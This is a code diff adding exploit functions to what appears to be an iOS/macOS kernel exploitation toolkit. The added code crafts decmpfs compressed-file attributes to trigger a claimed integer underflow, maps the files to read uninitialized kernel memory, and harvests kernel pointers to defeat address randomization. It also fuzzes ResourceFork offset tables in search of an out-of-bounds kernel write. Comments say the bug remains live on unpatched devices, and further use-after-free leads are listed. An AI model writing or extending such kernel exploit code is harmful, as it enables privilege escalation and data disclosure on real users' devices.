@@ -2095,6 +2095,207 @@ static void decmpfs_leak(void)
     printf("[i] 113910: leak probe done\n");
 }
 
+// ===== CVE-2026-???? "Bytes from the Abyss" — decmpfs bytes_read underflow =====
+// Tucker Willenborg: decmpfs_fetch_uncompressed_data -> type->fetch returns
+// bytes_read = decoded - skip; skip (offset&0xffff) can exceed decoded bytes
+// => u64 underflow => did_read huge => tail-zero memset skipped => page
+// committed UNINITIALIZED = kernel heap disclosure via mmap.
+// Fixed only in 26.6.1/15.8.2 — never backported to 18.7.x => ALIVE on XS.
+// Type 10 (Stored) + com.apple.ResourceFork 1-3 byte chunks leak 3 pages
+// (48kB) of kernel memory per 64kB chunk, ~2GB/s. Sandbox reachability:
+// same setxattr/chflags path as LZBITMAP probe.
+static int decmpfs_mkfile(const char *cpath, int type, uint64_t usize,
+                          const void *rsrc, size_t rsrclen, const void *inl, size_t inllen)
+{
+    uint8_t hdr[16 + 3786];
+    memset(hdr, 0, sizeof(hdr));
+    hdr[0]='f'; hdr[1]='p'; hdr[2]='m'; hdr[3]='c';
+    hdr[4]=type; hdr[5]=hdr[6]=hdr[7]=0;
+    memcpy(hdr + 8, &usize, 8);
+    if (inllen) memcpy(hdr + 16, inl, inllen);
+
+    int fd = open(cpath, O_CREAT | O_TRUNC | O_RDWR, 0644);
+    if (fd < 0) return -1;
+    close(fd);
+    int xr = setxattr(cpath, "com.apple.decmpfs", hdr, 16 + (inllen > 3786 ? 3786 : inllen), 0, XATTR_NOFOLLOW);
+    if (xr != 0) return xr;
+    if (rsrc && rsrclen) {
+        xr = setxattr(cpath, "com.apple.ResourceFork", rsrc, rsrclen, 0, XATTR_NOFOLLOW);
+        if (xr != 0) return 1000 + xr;
+    }
+    return chflags(cpath, 0x20);
+}
+
+static void decmpfs_scan_leak(const char *tag, uint8_t *m, size_t size,
+                              size_t stride, size_t loff, size_t hioff)
+{
+    // scan [loff,hioff) of every stride-byte region for kernel pointers
+    uint64_t seen[512]; int nseen = 0;
+    int nonzero = 0;
+    size_t regions = size / stride;
+    for (size_t r = 0; r < regions; r++) {
+        uint8_t *base = m + r * stride;
+        for (size_t off = loff; off + 8 <= hioff; off += 8) {
+            uint64_t v; memcpy(&v, base + off, 8);
+            if (!v) continue;
+            nonzero++;
+            if (qword_is_kptr(v) && nseen < 512) {
+                int dup = 0;
+                for (int k = 0; k < nseen; k++) if (seen[k] == v) { dup = 1; break; }
+                if (!dup) seen[nseen++] = v;
+            }
+        }
+    }
+    printf("[i] %s: scanned %zu regions nonzero=%d uniq_kptrs=%d\n",
+           tag, regions, nonzero, nseen);
+    for (int i = 0; i < nseen && i < 24; i++)
+        printf("[i] %s: kptr[%d] = 0x%llx\n", tag, i, (unsigned long long)seen[i]);
+    fflush(stdout);
+}
+
+static void decmpfs_abyss(void)
+{
+    printf("[i] abyss: Stored type-10 decmpfs underflow leak probe\n");
+    NSString *dir = NSTemporaryDirectory();
+    NSString *path = [dir stringByAppendingPathComponent:@"abyss.bin"];
+    const char *cpath = path.UTF8String;
+
+    // CHUNKS 1-byte-ish stored chunks; each 64kB chunk leaks pages 1-3
+    const int CHUNKS = 8;
+    const size_t CHUNK = 65536, SIZE = CHUNKS * CHUNK;
+    uint32_t table = (CHUNKS + 1) * 4;
+    uint8_t rsrc[4096]; memset(rsrc, 0, sizeof(rsrc));
+    memcpy(rsrc, &table, 4);
+    size_t roff = table;
+    for (int i = 0; i < CHUNKS; i++) {
+        uint32_t end = (uint32_t)(roff + 2);
+        memcpy(rsrc + 4 + 4 * i, &end, 4);
+        rsrc[roff++] = 0xCC; rsrc[roff++] = 'A';
+    }
+    size_t rlen = roff;
+
+    int mk = decmpfs_mkfile(cpath, 10, SIZE, rsrc, rlen, NULL, 0);
+    printf("[i] abyss: mkfile kr=%d\n", mk);
+    if (mk != 0) { unlink(cpath); return; }
+
+    int mfd = open(cpath, O_RDONLY);
+    if (mfd < 0) { printf("[i] abyss: reopen errno=%d\n", errno); unlink(cpath); return; }
+    uint8_t *m = mmap(NULL, SIZE, PROT_READ, MAP_PRIVATE, mfd, 0);
+    if (m == MAP_FAILED) {
+        printf("[i] abyss: mmap errno=%d\n", errno);
+        close(mfd); unlink(cpath); return;
+    }
+    madvise(m, SIZE, MADV_RANDOM);
+    // touch page 1 of each chunk (offset+16384) to trigger the decode+leak
+    volatile uint8_t t = 0;
+    for (int c = 0; c < CHUNKS; c++)
+        for (size_t p = CHUNK / 4; p < CHUNK; p += CHUNK / 4)
+            t ^= m[c * CHUNK + p];
+    printf("[i] abyss: touched, t=%#x scanning...\n", t);
+    decmpfs_scan_leak("abyss", m, SIZE, CHUNK, CHUNK/4, CHUNK);
+    munmap(m, SIZE);
+    close(mfd);
+    unlink(cpath);
+    printf("[i] abyss: probe done\n");
+}
+
+// ===== decmpfs ResourceFork table write-fuzz =====
+// end_offset[] is fully user-controlled (u32 cumulative). If the decoder
+// trusts it for write positioning without validation -> OOB kernel write.
+// Fuzz table_size / offsets / chunk counts / decmpfs type+usize combos.
+// Panic anywhere = primitive found; clean finish = surface is read-only.
+static void decmpfs_rsrc_fuzz(void)
+{
+    printf("[i] rsrcfz: ResourceFork table write-fuzz start\n");
+    NSString *dir = NSTemporaryDirectory();
+    NSString *path = [dir stringByAppendingPathComponent:@"rsfz.bin"];
+    const char *cpath = path.UTF8String;
+
+    // evil offset patterns for end_offset[i]
+    static const uint32_t EO[] = {
+        0, 1, 4, 8, 0x10, 0x100, 0x1000, 0x7fff, 0x8000,
+        0xffff, 0x10000, 0x7fffffff, 0x80000000, 0xffffff00, 0xffffffff
+    };
+    // decmpfs types that use ResourceFork: 8,10,12,14 (+4 inline variant)
+    static const int TYPES[] = {8, 10, 12, 14, 4};
+    static const uint64_t USZ[] = {0, 1, 4096, 65536, 0x100000, 0x1000000, 0xffffffffffffffffULL};
+
+    uint8_t rsrc[3800];
+    char tag[96];
+    int iter = 0;
+
+    // Phase A: fixed 8-entry table, mutate each offset position independently
+    for (unsigned t = 0; t < sizeof(TYPES)/sizeof(TYPES[0]); t++) {
+        for (unsigned u = 0; u < sizeof(USZ)/sizeof(USZ[0]); u++) {
+            for (unsigned pos = 0; pos < 8; pos++) {
+                for (unsigned e = 0; e < sizeof(EO)/sizeof(EO[0]); e++) {
+                    memset(rsrc, 0, sizeof(rsrc));
+                    uint32_t table = 9 * 4; // 8 chunks + terminator-ish
+                    memcpy(rsrc, &table, 4);
+                    // sane ascending baseline
+                    for (int i = 0; i < 8; i++) {
+                        uint32_t v = (uint32_t)(table + 4 * (i + 1));
+                        memcpy(rsrc + 4 + 4 * i, &v, 4);
+                    }
+                    // poison one slot
+                    memcpy(rsrc + 4 + 4 * pos, &EO[e], 4);
+                    // small chunk payload after table
+                    memset(rsrc + table, 0x41, 64);
+                    size_t rlen = table + 64;
+
+                    int mk = decmpfs_mkfile(cpath, TYPES[t], USZ[u], rsrc, rlen, NULL, 0);
+                    if (mk != 0) continue;
+                    int mfd = open(cpath, O_RDONLY);
+                    if (mfd < 0) { unlink(cpath); continue; }
+                    size_t msz = (USZ[u] > 0 && USZ[u] < (256*1024)) ? (size_t)USZ[u] : 65536;
+                    if (msz < 4096) msz = 4096;
+                    uint8_t *m = mmap(NULL, msz, PROT_READ, MAP_PRIVATE, mfd, 0);
+                    if (m != MAP_FAILED) {
+                        volatile uint8_t acc = 0;
+                        for (size_t off = 0; off < msz; off += 16384)
+                            acc ^= m[off];
+                        (void)acc;
+                        munmap(m, msz);
+                    }
+                    close(mfd);
+                    unlink(cpath);
+                    iter++;
+                    if ((iter & 0x3f) == 0) {
+                        snprintf(tag, sizeof(tag), "rsrcfz iter=%d type=%d", iter, TYPES[t]);
+                        printf("[i] %s\n", tag); fflush(stdout);
+                    }
+                }
+            }
+        }
+    }
+    printf("[i] rsrcfz: phase A done iter=%d\n", iter);
+
+    // Phase B: random table_size + random offsets blob
+    srand(0xC0FFEE);
+    for (int i = 0; i < 400; i++) {
+        memset(rsrc, 0, sizeof(rsrc));
+        size_t rlen = 4 + (rand() % 900) * 4;
+        if (rlen > sizeof(rsrc)) rlen = sizeof(rsrc);
+        for (size_t j = 0; j < rlen; j += 4)
+            *(uint32_t *)(rsrc + j) = (uint32_t)rand();
+        int mk = decmpfs_mkfile(cpath, 10, 0x40000, rsrc, rlen, NULL, 0);
+        if (mk != 0) continue;
+        int mfd = open(cpath, O_RDONLY);
+        if (mfd < 0) { unlink(cpath); continue; }
+        uint8_t *m = mmap(NULL, 0x40000, PROT_READ, MAP_PRIVATE, mfd, 0);
+        if (m != MAP_FAILED) {
+            volatile uint8_t acc = 0;
+            for (size_t off = 0; off < 0x40000; off += 16384) acc ^= m[off];
+            (void)acc;
+            munmap(m, 0x40000);
+        }
+        close(mfd);
+        unlink(cpath);
+        if ((i & 0x3f) == 0) { printf("[i] rsrcfz rand iter=%d\n", i); fflush(stdout); }
+    }
+    printf("[i] rsrcfz: fuzz done\n");
+}
+
 static void jpeg_fuzz43816(void)
 {
     printf("[i] 43816: AppleJPEGDriver UAF fuzz start\n");
@@ -2511,6 +2712,8 @@ static void ds_probe(void)
         // ds_probe removed from auto-run - map_and_slide EINVAL dead end.
         svc_open_census();        // map reachable kernel attack surface first
         decmpfs_leak();           // 113910 LZBITMAP kernel mem disclosure (KASLR!)
+        decmpfs_abyss();          // decmpfs bytes_read underflow -> uninit kernel pages
+        decmpfs_rsrc_fuzz();      // ResourceFork end_offset table -> OOB write hunt
         jpeg_fuzz43816();          // 43816 JPEG UAF - alive on 18.7.8, hottest lead
         ave_raw_probes();          // 64747 raw userclient (expect e00002e2)
         ave_recon();               // 64747 VT HEVC 10-bit multipass dims fuzz
